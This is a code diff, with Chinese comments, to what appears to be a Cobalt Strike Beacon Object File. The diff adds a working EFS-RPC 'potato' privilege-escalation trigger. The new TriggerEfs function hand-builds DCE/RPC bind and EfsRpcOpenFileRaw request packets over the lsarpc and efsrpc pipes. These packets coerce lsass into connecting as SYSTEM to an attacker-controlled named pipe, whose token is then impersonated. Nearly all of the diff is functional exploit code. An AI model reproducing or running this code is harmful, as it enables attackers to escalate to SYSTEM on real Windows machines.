@@ -54,6 +54,7 @@ DECLSPEC_IMPORT BOOL   WINAPI KERNEL32$RevertToSelf(void);
 
 DECLSPEC_IMPORT HANDLE WINAPI KERNEL32$CreateFileA(LPCSTR, DWORD, DWORD, LPSECURITY_ATTRIBUTES, DWORD, DWORD, HANDLE);
 DECLSPEC_IMPORT BOOL   WINAPI KERNEL32$WriteFile(HANDLE, LPCVOID, DWORD, LPDWORD, LPOVERLAPPED);
+DECLSPEC_IMPORT BOOL   WINAPI KERNEL32$ReadFile(HANDLE, LPVOID, DWORD, LPDWORD, LPOVERLAPPED);
 DECLSPEC_IMPORT BOOL   WINAPI KERNEL32$CloseHandle(HANDLE);
 DECLSPEC_IMPORT HANDLE WINAPI KERNEL32$GetCurrentProcess(void);
 DECLSPEC_IMPORT DWORD  WINAPI KERNEL32$GetLastError(void);
@@ -105,6 +106,137 @@ static BOOL BuildPipeName(void)
     return TRUE;
 }
 
+// ---- 最小 DCE/RPC 客户端（mode 2：MS-EFSRPC，EfsPotato / SharpEfsPotato 路线）----
+// 不走 rpcrt4 的 RPC 运行时（BOF 里加载 rpcrt4 会带来一串 CRT 依赖），
+// 直接在命名管道上按 DCE/RPC 5.0 手写 bind + request 两个 PDU。
+// 接口：efsrpc  c681d488-d850-11d0-8c52-00c04fd90f7e v1.0
+// 方法：opnum 0 = EfsRpcOpenFileRaw(handle, FileName, Flags)
+// 语义：lsass 以 SYSTEM 身份解析 FileName → 主动连 \\127.0.0.1\pipe\<我们的管道>
+//       → 我们 ImpersonateNamedPipeClient 就拿到 SYSTEM 令牌。
+static void Put16(BYTE* p, unsigned short v) { p[0] = (BYTE)v; p[1] = (BYTE)(v >> 8); }
+static void Put32(BYTE* p, unsigned int v)
+{ p[0] = (BYTE)v; p[1] = (BYTE)(v >> 8); p[2] = (BYTE)(v >> 16); p[3] = (BYTE)(v >> 24); }
+
+static void RpcHdr(BYTE* b, BYTE ptype, unsigned int fragLen, unsigned int callId)
+{
+    b[0] = 5; b[1] = 0; b[2] = ptype; b[3] = 0x03;   /* ver, minor, ptype, FIRST|LAST frag */
+    b[4] = 0x10; b[5] = 0; b[6] = 0; b[7] = 0;       /* drep: little-endian, ASCII, IEEE */
+    Put16(b + 8, (unsigned short)fragLen);
+    Put16(b + 10, 0);                                 /* auth_len */
+    Put32(b + 12, callId);
+}
+
+// 返回 TRUE 表示请求已发出（是否真的把 SYSTEM 引到管道上，由 ConnectNamedPipe 判定）
+static BOOL TriggerEfs(void)
+{
+    static const BYTE kEfsrpc[16] = {
+        0x88,0xD4,0x81,0xC6, 0x50,0xD8, 0xD0,0x11, 0x8C,0x52,0x00,0xC0,0x4F,0xD9,0x0F,0x7E };
+    static const BYTE kNdr[16] = {
+        0x04,0x5D,0x88,0x8A, 0xEB,0x1C, 0xC9,0x11, 0x9F,0xE8,0x00,0xC0,0x4F,0xD9,0x12,0x2F };
+    static const char* kPipes[2] = { "\\\\.\\pipe\\lsarpc", "\\\\.\\pipe\\efsrpc" };
+
+    /* 目标：\\127.0.0.1\pipe\<我们的管道名>（g_pipeName 形如 \\.\pipe\<hex>） */
+    char unc[260];
+    {
+        const char* p = g_pipeName;
+        if (p[0] == '\\' && p[1] == '\\' && p[2] == '.' && p[3] == '\\' && p[4] == 'p')
+            p += 9;                       /* 跳过 \\.\pipe */
+        else
+            p = g_pipeName;
+        const char* pre = "\\\\127.0.0.1\\pipe\\";
+        int i = 0;
+        while (pre[i]) { unc[i] = pre[i]; i++; }
+        int j = 0;
+        while (p[j] && i < (int)sizeof(unc) - 2) { unc[i++] = p[j++]; }
+        unc[i] = 0;
+    }
+    int uncChars = 0;
+    while (unc[uncChars]) uncChars++;
+
+    for (int pi = 0; pi < 2; pi++) {
+        HANDLE h = KERNEL32$CreateFileA(kPipes[pi], GENERIC_READ | GENERIC_WRITE, 0, NULL,
+                                        OPEN_EXISTING, 0, NULL);
+        if (h == INVALID_HANDLE_VALUE) {
+            BeaconPrintf(CALLBACK_OUTPUT, "efs: open %s failed (%lu)\n", kPipes[pi], KERNEL32$GetLastError());
+            continue;
+        }
+        DWORD wrote = 0, read = 0;
+        BYTE resp[1024];
+
+        /* ---- 1) BIND ---- */
+        BYTE bind[128];
+        int i = 16;
+        Put16(bind + i, 4280); i += 2;                 /* max_xmit_frag */
+        Put16(bind + i, 4280); i += 2;                 /* max_recv_frag */
+        Put32(bind + i, 0);    i += 4;                 /* assoc_group */
+        bind[i++] = 1; bind[i++] = 0;                  /* num_ctx_items, reserved */
+        Put16(bind + i, 0);    i += 2;                 /* p_cont_id */
+        bind[i++] = 1; bind[i++] = 0;                  /* num_transfer_syntaxes, reserved */
+        for (int k = 0; k < 16; k++) bind[i++] = kEfsrpc[k];
+        Put16(bind + i, 1); i += 2; Put16(bind + i, 0); i += 2;   /* if_ver 1.0 */
+        for (int k = 0; k < 16; k++) bind[i++] = kNdr[k];
+        Put16(bind + i, 2); i += 2; Put16(bind + i, 0); i += 2;   /* NDR ver 2.0 */
+        RpcHdr(bind, 11 /*BIND*/, (unsigned int)i, 1);
+
+        if (!KERNEL32$WriteFile(h, bind, (DWORD)i, &wrote, NULL) || wrote != (DWORD)i) {
+            BeaconPrintf(CALLBACK_OUTPUT, "efs: bind write failed (%lu)\n", KERNEL32$GetLastError());
+            KERNEL32$CloseHandle(h);
+            continue;
+        }
+        if (!KERNEL32$ReadFile(h, resp, sizeof(resp), &read, NULL) || read < 16) {
+            BeaconPrintf(CALLBACK_OUTPUT, "efs: bind read failed (%lu)\n", KERNEL32$GetLastError());
+            KERNEL32$CloseHandle(h);
+            continue;
+        }
+        /* ptype 12 = BIND_ACK, 13 = BIND_NACK, 15 = FAULT */
+        if (resp[2] != 12) {
+            BeaconPrintf(CALLBACK_OUTPUT, "efs: %s bind rejected (ptype=%u)\n", kPipes[pi], (unsigned)resp[2]);
+            KERNEL32$CloseHandle(h);
+            continue;
+        }
+
+        /* ---- 2) REQUEST: EfsRpcOpenFileRaw(handle, FileName, Flags) ---- */
+        BYTE req[600];
+        int q = 16;
+        int stubStart = 24;                            /* 16 hdr + alloc_hint(4) + ctx(2) + opnum(2) */
+        int s = stubStart;
+        Put32(req + s, 0x00020000); s += 4;            /* 唯一指针 referent id */
+        Put32(req + s, (unsigned int)(uncChars + 1)); s += 4;   /* max_count（含结尾 0） */
+        Put32(req + s, 0); s += 4;                              /* offset */
+        Put32(req + s, (unsigned int)uncChars); s += 4;         /* actual_count */
+        for (int k = 0; k < uncChars; k++) { req[s++] = (BYTE)unc[k]; req[s++] = 0; }
+        req[s++] = 0; req[s++] = 0;                    /* 结尾 NUL */
+        while ((s - stubStart) & 3) req[s++] = 0;      /* 4 字节对齐 */
+        Put32(req + s, 1); s += 4;                     /* Flags = 1 */
+
+        int stubLen = s - stubStart;
+        Put32(req + q, (unsigned int)stubLen); q += 4; /* alloc_hint */
+        Put16(req + q, 0); q += 2;                     /* p_cont_id */
+        Put16(req + q, 0); q += 2;                     /* opnum 0 = EfsRpcOpenFileRaw */
+        RpcHdr(req, 0 /*REQUEST*/, (unsigned int)s, 2);
+
+        if (!KERNEL32$WriteFile(h, req, (DWORD)s, &wrote, NULL) || wrote != (DWORD)s) {
+            BeaconPrintf(CALLBACK_OUTPUT, "efs: request write failed (%lu)\n", KERNEL32$GetLastError());
+            KERNEL32$CloseHandle(h);
+            continue;
+        }
+        if (KERNEL32$ReadFile(h, resp, sizeof(resp), &read, NULL) && read >= 16) {
+            unsigned int status = 0;
+            if (read >= 28) status = (unsigned int)resp[24] | ((unsigned int)resp[25] << 8)
+                                   | ((unsigned int)resp[26] << 16) | ((unsigned int)resp[27] << 24);
+            BeaconPrintf(CALLBACK_OUTPUT, "efs: %s request sent, ptype=%u status=0x%08x\n",
+                         kPipes[pi], (unsigned)resp[2], status);
+        } else {
+            BeaconPrintf(CALLBACK_OUTPUT, "efs: %s request sent (no response parse)\n", kPipes[pi]);
+        }
+
+        KERNEL32$CloseHandle(h);
+        return TRUE;    /* 请求已发出；是否真的连上来由 ConnectNamedPipe 决定 */
+    }
+    BeaconPrintf(CALLBACK_ERROR, "efs: no usable RPC pipe (lsarpc / efsrpc)\n");
+    return FALSE;
+}
+
 // 触发端：把高权限连接送到管道上。返回 TRUE 表示已有人连上来。
 static BOOL TriggerSeImpersonate(int mode)
 {
@@ -148,10 +280,15 @@ static BOOL TriggerSeImpersonate(int mode)
     }
 
     if (mode == 2) {
-        // 逐变体移植位：DCOM / RpcSs / EFS-RPC / WinRM 等触发代码写在这个分支。
-        // 返回 TRUE 表示"触发已发出"，是否真的连上由后面的 ConnectNamedPipe 判定。
+        // EFS-RPC 触发（EfsPotato / SharpEfsPotato 路线）：lsass 以 SYSTEM 身份解析
+        // \\127.0.0.1\pipe\<管道> → 主动连上我们的管道。
+        return TriggerEfs();
+    }
+
+    if (mode == 4) {
+        // 保留给后续变体（DCOM / RpcSs / WinRM）：同一接口，换 trigger 函数即可。
         BeaconPrintf(CALLBACK_ERROR,
-                     "mode 2: port the variant trigger here (see bof/triggers/README.md)\n");
+                     "mode 4: DCOM/RpcSs/WinRM trigger not ported yet (see bof/triggers/README.md)\n");
         return FALSE;
     }
 
